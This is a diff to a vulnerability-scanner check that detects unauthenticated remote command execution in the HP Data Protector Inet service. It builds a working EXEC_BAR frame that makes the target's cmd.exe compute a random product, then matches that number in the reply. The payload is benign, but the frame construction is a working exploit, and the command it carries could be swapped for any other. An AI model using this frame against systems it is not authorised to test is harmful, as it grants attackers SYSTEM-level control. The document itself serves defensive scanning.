@@ -14,41 +14,44 @@
 #
 # INTRUSIVE — REAL, BENIGN EXPLOITATION. The feed sends ONE EXEC_BAR frame that
 # makes cmd.exe run
-#     /c echo NOCTIS&set /a A*B
-# where A and B are random 4-digit numbers chosen per scan. cmd.exe prints
-# "NOCTIS", a line break, then the product A*B (computed by the target) and
-# exits: nothing is written, nothing persists, no account is touched.
-# The finding fires only when the reply carries "NOCTIS" followed by a line
-# break AND the product as a standalone number — the product is never in the
-# request, and a service that echoes the frame back shows "NOCTIS&" and "A*B",
-# which do not match.
+#     /c set /a A*B
+# where A and B are random 4-digit numbers chosen per scan. cmd.exe prints the
+# product A*B (computed by the target) and exits: nothing is written, nothing
+# persists, no account is touched. The finding fires only when the reply
+# carries the product as a standalone number (ASCII or UTF-16LE) — the product
+# is never in the request, so a service that echoes the frame back ("A*B")
+# does not match. The arguments carry no cmd metacharacter (no "&", quotes or
+# redirection), like the NVT's, so they work however the agent builds the
+# command line.
 #
 # Better than the OpenVAS NVT:
 #   - the NVT runs `net user usr p@ss!23 /help` and requires the English help
 #     text ("NET USER" + "The name of the user account can have"), so it misses
-#     every non-English Windows; the computed marker is locale-independent;
-#   - the marker is computed by the target (arithmetic), which proves execution
+#     every non-English Windows; the computed number is locale-independent;
+#   - the number is computed by the target (arithmetic), which proves execution
 #     rather than a string the target might return anyway;
-#   - the NVT declares a frame length of 316 bytes for a 326-byte payload (the
-#     trailing CRLF/NUL terminators are cut); the feed sends the exact length;
-#   - output split across several Inet frames is matched (the marker and the
-#     product are searched independently, after dropping the UTF-16 NULs).
+#   - output split across several Inet frames or reads is matched: the raw
+#     reply bytes are accumulated and searched, so a frame length prefix or a
+#     NUL terminator next to the number cannot break or fake the match.
+#   - the frame declares its exact length (0x14a for this payload); the NVT
+#     declares 316 bytes for its 326-byte payload, so its trailing CRLF/NUL
+#     terminators are not counted. The exact length is the protocol's rule but
+#     has not been checked against a live agent (none available).
 #
 # Limits:
 #   - Windows agents only (cmd.exe path, like the NVT); a UNIX agent does not
-#     produce the marker (false negative, no false positive).
+#     produce the number (false negative, no false positive).
 #   - an engine read gives up after 500 ms without a first byte (#1336): the
-#     socket stays open (tcp_open) and, while the marker has not been seen, the
+#     socket stays open (tcp_open) and, while the number has not been seen, the
 #     feed waits and reads again twice (2 s, then 3 s) with an empty tcp_send —
-#     the command still runs exactly once. Output later than ~6 s is missed.
-#   - the reply is read as lossy text: an agent answering in a codepage other
-#     than ASCII/UTF-16LE for digits is not expected (digits are ASCII-safe).
+#     the command still runs exactly once. Output later than ~6 s is missed
+#     (the NVT waits 7 s, but for the slower `net user /help`).
 uid: 786bcf8b-a268-4826-a33f-47c61055f7ae
 name: "HP Data Protector unauthenticated EXEC_BAR remote command execution"
 description: |
   The HP (OpenView Storage) Data Protector Inet service (TCP 5555) ran a
   command sent by an unauthenticated peer: an EXEC_BAR request made cmd.exe
-  compute and print a per-scan marker, which came back on the socket.
+  compute and print a per-scan number, which came back on the socket.
   Data Protector 6.2x, 7.x, 8.x and 9.x before the ZDI-14-001/002 fixes let any
   remote attacker execute arbitrary commands as SYSTEM.
 cves: [CVE-2013-2344, CVE-2013-2345, CVE-2013-2346, CVE-2013-2347, CVE-2013-2348, CVE-2013-2349, CVE-2013-2350, CVE-2013-6195, CVE-2011-0923, CVE-2014-2623]
@@ -81,7 +84,7 @@ steps:
     code: |
       let a = rand_int(1000, 9999);
       let b = rand_int(1000, 9999);
-      let args = "/c echo NOCTIS&set /a " + a + "*" + b;
+      let args = "/c set /a " + a + "*" + b;
       let fields = "2| hpdp1| 0| | | ENU| 11| EXEC_BAR|";
       for i in 0..10 { fields += " AAAA|"; }
       fields += " c:\\windows\\system32\\cmd.exe| | " + args + "\r\n\r\n||";
@@ -89,9 +92,14 @@ steps:
       for c in fields.chars() {
         if c == '|' { body += "0000"; } else { body += hexstr(c.to_string()) + "00"; }
       }
+      let product = "" + (a * b);
+      let u16 = "";
+      for c in product.chars() { u16 += hexstr(c.to_string()) + "00"; }
       #{
         frame: p32be(strlen(body) / 2) + body,
-        product: "" + (a * b),
+        product: product,
+        p_hex: hexstr(product),
+        p_u16: u16,
         args: args
       }
 
@@ -100,7 +108,7 @@ steps:
     action: script
     store_as: s
     code: |
-      #{ found: false, text: "" }
+      #{ found: false, hex: "", text: "" }
 
   # 2 — keep one socket for the whole exchange: the agent answers only after
   #     cmd.exe has run, which can outlast one 500 ms read.
@@ -121,15 +129,30 @@ steps:
     timeout_secs: 10
     store_as: r1
 
-  # Drop the UTF-16 NULs, then require "NOCTIS" + line break (cmd's echo, not
-  # the reflected "NOCTIS&") and the product as a standalone number.
+  # Look for the product in everything read so far, as ASCII or UTF-16LE, at a
+  # byte boundary and not glued to another digit (a standalone number). The
+  # raw bytes are used, not the text, so a NUL terminator or the next frame's
+  # length prefix can never merge with it.
   - id: scan-r1
     action: script
     condition: "conn.connected == true"
     store_as: s
     code: |
-      let t = s.text + (if type_of(r1.response) == "string" { ereg_replace("\\x00", "", r1.response) } else { "" });
-      #{ found: ereg("NOCTIS[\\r\\n]", t) && ereg("(^|[^0-9])" + x.product + "([^0-9]|$)", t), text: t }
+      let h = s.hex + (if type_of(r1.response_hex) == "string" { tolower(r1.response_hex) } else { "" });
+      let t = s.text + (if type_of(r1.response) == "string" { r1.response } else { "" });
+      let found = false;
+      for m in [x.p_hex, x.p_u16] {
+        let w = if m == x.p_u16 { 4 } else { 2 };
+        let digit = if w == 2 { "^3[0-9]$" } else { "^3[0-9]00$" };
+        let i = h.index_of(m);
+        while i >= 0 && !found {
+          let before = if i >= w { h.sub_string(i - w, w) } else { "" };
+          let j = i + m.len();
+          let after = if j + w <= h.len() { h.sub_string(j, w) } else { "" };
+          if i % 2 == 0 && !ereg(digit, before) && !ereg(digit, after) { found = true; } else { i = h.index_of(m, i + 1); }
+        }
+      }
+      #{ found: found, hex: h, text: t }
 
   # 4 — late output: wait, then read again on the same socket without sending
   #     anything (an empty tcp_send only reads). The command is not re-run.
@@ -150,8 +173,21 @@ steps:
     condition: "conn.connected == true && s.found == false"
     store_as: s
     code: |
-      let t = s.text + (if type_of(r2.response) == "string" { ereg_replace("\\x00", "", r2.response) } else { "" });
-      #{ found: ereg("NOCTIS[\\r\\n]", t) && ereg("(^|[^0-9])" + x.product + "([^0-9]|$)", t), text: t }
+      let h = s.hex + (if type_of(r2.response_hex) == "string" { tolower(r2.response_hex) } else { "" });
+      let t = s.text + (if type_of(r2.response) == "string" { r2.response } else { "" });
+      let found = false;
+      for m in [x.p_hex, x.p_u16] {
+        let w = if m == x.p_u16 { 4 } else { 2 };
+        let digit = if w == 2 { "^3[0-9]$" } else { "^3[0-9]00$" };
+        let i = h.index_of(m);
+        while i >= 0 && !found {
+          let before = if i >= w { h.sub_string(i - w, w) } else { "" };
+          let j = i + m.len();
+          let after = if j + w <= h.len() { h.sub_string(j, w) } else { "" };
+          if i % 2 == 0 && !ereg(digit, before) && !ereg(digit, after) { found = true; } else { i = h.index_of(m, i + 1); }
+        }
+      }
+      #{ found: found, hex: h, text: t }
 
   - id: wait-2
     action: sleep
@@ -170,8 +206,21 @@ steps:
     condition: "conn.connected == true && s.found == false"
     store_as: s
     code: |
-      let t = s.text + (if type_of(r3.response) == "string" { ereg_replace("\\x00", "", r3.response) } else { "" });
-      #{ found: ereg("NOCTIS[\\r\\n]", t) && ereg("(^|[^0-9])" + x.product + "([^0-9]|$)", t), text: t }
+      let h = s.hex + (if type_of(r3.response_hex) == "string" { tolower(r3.response_hex) } else { "" });
+      let t = s.text + (if type_of(r3.response) == "string" { r3.response } else { "" });
+      let found = false;
+      for m in [x.p_hex, x.p_u16] {
+        let w = if m == x.p_u16 { 4 } else { 2 };
+        let digit = if w == 2 { "^3[0-9]$" } else { "^3[0-9]00$" };
+        let i = h.index_of(m);
+        while i >= 0 && !found {
+          let before = if i >= w { h.sub_string(i - w, w) } else { "" };
+          let j = i + m.len();
+          let after = if j + w <= h.len() { h.sub_string(j, w) } else { "" };
+          if i % 2 == 0 && !ereg(digit, before) && !ereg(digit, after) { found = true; } else { i = h.index_of(m, i + 1); }
+        }
+      }
+      #{ found: found, hex: h, text: t }
 
   - id: close-inet
     action: tcp_close
@@ -183,7 +232,7 @@ steps:
     condition: "s.found == true"
     store_as: out
     code: |
-      let t = ereg_replace("[^ -~]+", " ", s.text);
+      let t = ereg_replace("[^ -~]+", " ", ereg_replace("\\x00", "", s.text));
       if strlen(t) > 200 { t = substr(t, 0, 199); }
       t
 
@@ -195,8 +244,8 @@ steps:
     on_match:
       finding:
         title: "HP Data Protector unauthenticated EXEC_BAR remote command execution"
-        description: "The Data Protector Inet service ran an unauthenticated EXEC_BAR request: cmd.exe printed NOCTIS and computed the per-scan product {{x.product}}, confirming remote command execution as SYSTEM."
+        description: "The Data Protector Inet service ran an unauthenticated EXEC_BAR request: cmd.exe computed and printed the per-scan product {{x.product}}, which is not in the request, confirming remote command execution as SYSTEM."
         remediation: "Apply the HP Data Protector patches for ZDI-14-001/002 (CVE-2013-2344..2350, CVE-2013-6195, CVE-2011-0923, CVE-2014-2623) or upgrade to a fixed release, and restrict TCP 5555 to the Cell Manager."
         confidence_delta: 0.65
         qod: 97
-        evidence: "EXEC_BAR cmd.exe {{x.args}} on TCP {{port}} returned NOCTIS and the computed product {{x.product}}; reply text: {{out}}"
+        evidence: "EXEC_BAR cmd.exe {{x.args}} on TCP {{port}} returned the computed product {{x.product}}; reply text: {{out}}"
